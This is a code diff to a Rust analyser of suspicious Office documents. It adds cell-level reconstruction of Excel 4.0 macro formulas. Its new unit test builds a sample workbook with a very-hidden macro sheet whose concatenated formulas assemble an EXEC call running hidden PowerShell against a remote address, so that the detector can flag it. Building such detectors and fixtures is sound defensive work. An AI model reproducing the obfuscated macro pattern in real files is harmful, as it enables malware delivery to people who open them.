@@ -9,6 +9,7 @@
 use crate::document::DocumentFeatures;
 use crate::{ole, zip};
 use regex::Regex;
+use std::sync::OnceLock;
 
 /// The most bytes that one part may have.
 const LARGEST_PART: usize = 32 << 20;
@@ -321,9 +322,8 @@ pub fn examine_inside(data: &[u8], depth: usize) -> DocumentFeatures {
 
     let mut types = String::new();
     let mut read_total = 0;
-    // A cell with a formula, in the sheet of an Excel 4.0 macro
-    let cells = Regex::new(r#"(?s)<c\b[^>]*?\br="([A-Z]+[0-9]+)"[^>]*>\s*<f\b[^>]*>(.*?)</f>"#)
-        .expect("a fixed pattern");
+    // The cells of the sheets of a workbook, to work out what its macros build
+    let mut book = crate::cells::Book::default();
     for entry in &entries {
         let name = entry.name.as_str();
         let lower = name.to_ascii_lowercase();
@@ -383,22 +383,25 @@ pub fn examine_inside(data: &[u8], depth: usize) -> DocumentFeatures {
             }
             features.embed(name, &bytes);
         } else if is_records {
-            crate::xlsb::part(&mut features, name, &bytes);
+            crate::xlsb::part(&mut features, &mut book, name, &bytes);
         } else if is_markup {
             let xml = String::from_utf8_lossy(&bytes);
             if name == "[Content_Types].xml" {
                 types = xml.to_string();
             } else if ending == "rels" {
                 relationships(&mut features, name, &xml);
-            } else {
-                content(&mut features, name, &xml);
-                if lower.contains("/macrosheets/") {
-                    // The formulas of an Excel 4.0 macro, each with the cell it is in
-                    for cell in cells.captures_iter(&xml) {
-                        let place = format!("{name} {}", &cell[1]);
-                        crate::xlm::text_formula(&mut features, &place, &plain(&cell[2]));
+                if lower.starts_with("xl/_rels/workbook.") {
+                    for tag in tags(&xml, "Relationship") {
+                        if let (Some(id), Some(part)) =
+                            (attribute(tag, "Id"), attribute(tag, "Target"))
+                        {
+                            book.relate(&id, &part);
+                        }
                     }
                 }
+            } else {
+                content(&mut features, name, &xml);
+                workbook_cells(&mut features, &mut book, name, &xml);
             }
         } else {
             if is_embedded && !lower.contains("/activex/") {
@@ -423,8 +426,105 @@ pub fn examine_inside(data: &[u8], depth: usize) -> DocumentFeatures {
             }
         }
     }
+    book.finish(&mut features);
     features.description = description(&names, &types);
     features
+}
+
+/// Adds what an XML part of a workbook says about its cells to `book`: the sheets and the
+/// names of the workbook, the texts that cells share, and the cells of a sheet. The
+/// formulas of an Excel 4.0 macro sheet are noted, each with the cell it is in.
+fn workbook_cells(
+    features: &mut DocumentFeatures,
+    book: &mut crate::cells::Book,
+    name: &str,
+    xml: &str,
+) {
+    use crate::xlm::Value;
+    static PATTERNS: OnceLock<[Regex; 5]> = OnceLock::new();
+    let [cells, formula, value, shared, defined] = PATTERNS.get_or_init(|| {
+        [
+            r"(?s)<c\s([^>]*?)(?:/>|>(.*?)</c>)",
+            r"(?s)<f\b[^>]*>(.*?)</f>",
+            r"(?s)<v\b[^>]*>(.*?)</v>",
+            r"(?s)<si\b[^>]*>(.*?)</si>",
+            r"(?s)<definedName\b([^>]*)>(.*?)</definedName>",
+        ]
+        .map(|pattern| Regex::new(pattern).expect("a fixed pattern"))
+    });
+    // The value of an attribute, in a tag that a program wrote
+    let said = |tag: &str, name: &str| -> Option<String> {
+        let opening = format!("{name}=\"");
+        tag.match_indices(&opening)
+            .find(|(at, _)| {
+                tag[..*at]
+                    .chars()
+                    .next_back()
+                    .is_none_or(char::is_whitespace)
+            })
+            .and_then(|(at, _)| {
+                let start = at + opening.len();
+                Some(tag[start..start + tag[start..].find('"')?].to_string())
+            })
+    };
+    let lower = name.to_ascii_lowercase();
+    if lower == "xl/workbook.xml" {
+        for tag in tags(xml, "sheet") {
+            if let (Some(sheet), Some(id)) = (attribute(tag, "name"), attribute(tag, "id")) {
+                book.list(&sheet, &id);
+            }
+        }
+        for found in defined.captures_iter(xml) {
+            let defined = attribute(&found[1], "name").unwrap_or_default();
+            book.name(&defined, crate::xlm::parse(&plain(&found[2]), None));
+        }
+    } else if lower == "xl/sharedstrings.xml" {
+        for found in shared.captures_iter(xml) {
+            book.text(text_of(&found[1], "t"));
+        }
+    }
+    let is_macro = lower.contains("/macrosheets/");
+    if !is_macro && !lower.starts_with("xl/worksheets/") {
+        return;
+    }
+    let page = book.sheet(name, "", is_macro, false);
+    for cell in cells.captures_iter(xml) {
+        let Some(at) = said(&cell[1], "r") else {
+            continue;
+        };
+        let Some((row, column)) = crate::xlm::cell_at(&at, None) else {
+            continue;
+        };
+        let place = (page, row, column);
+        let inside = cell.get(2).map_or("", |inside| inside.as_str());
+        let kind = said(&cell[1], "t").unwrap_or_default();
+        let held = value.captures(inside).map(|found| plain(&found[1]));
+        match (kind.as_str(), held) {
+            ("s", Some(number)) => {
+                if let Ok(number) = number.trim().parse() {
+                    book.shares(place, number);
+                }
+            }
+            ("inlineStr", _) => book.value(place, Value::Text(text_of(inside, "t"))),
+            ("str", Some(text)) => book.value(place, Value::Text(text)),
+            ("b", Some(text)) => book.value(place, Value::Bool(text.trim() == "1")),
+            ("" | "n", Some(text)) => {
+                if let Ok(number) = text.trim().parse() {
+                    book.value(place, Value::Number(number));
+                }
+            }
+            _ => {}
+        }
+        if is_macro {
+            if let Some(found) = formula.captures(inside) {
+                let label = format!("{name} {at}");
+                if let Some(formula) = crate::xlm::text_formula(features, &label, &plain(&found[1]))
+                {
+                    book.formula(place, formula);
+                }
+            }
+        }
+    }
 }
 
 #[cfg(test)]
@@ -795,6 +895,36 @@ mod tests {
     }
 
     #[test]
+    fn what_excel4_macros_build_is_worked_out() {
+        let workbook = br#"<workbook xmlns:r="x"><sheets><sheet name="Data" sheetId="1" r:id="rId1"/><sheet name="Macro1" sheetId="2" state="veryHidden" r:id="rId2"/></sheets><definedNames><definedName name="start">Data!$B$1</definedName></definedNames></workbook>"#;
+        let related = br#"<Relationships><Relationship Id="rId1" Type="t" Target="worksheets/sheet1.xml"/><Relationship Id="rId2" Type="t" Target="macrosheets/sheet1.xml"/></Relationships>"#;
+        let texts =
+            br#"<sst><si><t>unused</t></si><si><r><t>power</t></r><r><t>shell </t></r></si></sst>"#;
+        let data = br#"<worksheet><sheetData><row r="1"><c r="A1" t="s"><v>1</v></c><c r="B1" t="inlineStr"><is><t>-w hidden </t></is></c><c r="C1" s="2"/><c r="D1"><v>104</v></c></row></sheetData></worksheet>"#;
+        let sheet = br#"<xm:macrosheet><sheetData><row r="1"><c r="A1"><f>CHAR(Data!D1)&amp;"ttp://198.51.100.7/a"</f><v>0</v></c></row><row r="2"><c r="A2" t="b"><f>EXEC(Data!A1&amp;start&amp;A1)</f><v>1</v></c></row></sheetData></xm:macrosheet>"#;
+        let features = examine(&excel(&[
+            ("xl/macrosheets/sheet1.xml", sheet),
+            ("xl/workbook.xml", workbook),
+            ("xl/_rels/workbook.xml.rels", related),
+            ("xl/sharedStrings.xml", texts),
+            ("xl/worksheets/sheet1.xml", data),
+        ]));
+        let worked = features
+            .indicators
+            .iter()
+            .find(|indicator| indicator.id == "xlm_worked_out")
+            .expect("worked out");
+        assert_eq!(
+            worked.evidence,
+            [
+                "xl/macrosheets/sheet1.xml A1: \"http://198.51.100.7/a\"",
+                "xl/macrosheets/sheet1.xml A2: EXEC(\"powershell -w hidden http://198.51.100.7/a\")"
+            ]
+        );
+        assert!(features.has("hidden_url"));
+    }
+
+    #[test]
     fn binary_workbooks_are_read() {
         use crate::xlsb::samples::{formula_cell, name, sheet, text_token};
         let mut workbook = sheet("Sheet1", 0, 1);
@@ -823,7 +953,7 @@ mod tests {
         assert_eq!(features.indicators[0].evidence, ["Macro1 (veryHidden)"]);
         assert_eq!(
             features.indicators[3].evidence,
-            ["xl/macrosheets/sheet1.bin A1: EXEC with \"powershell -w hidden http://198.51.100.7/a\""]
+            ["xl/macrosheets/sheet1.bin A1: EXEC(\"powershell -w hidden http://198.51.100.7/a\")"]
         );
         assert!(features.text.contains("http://198.51.100.7/a"));
     }
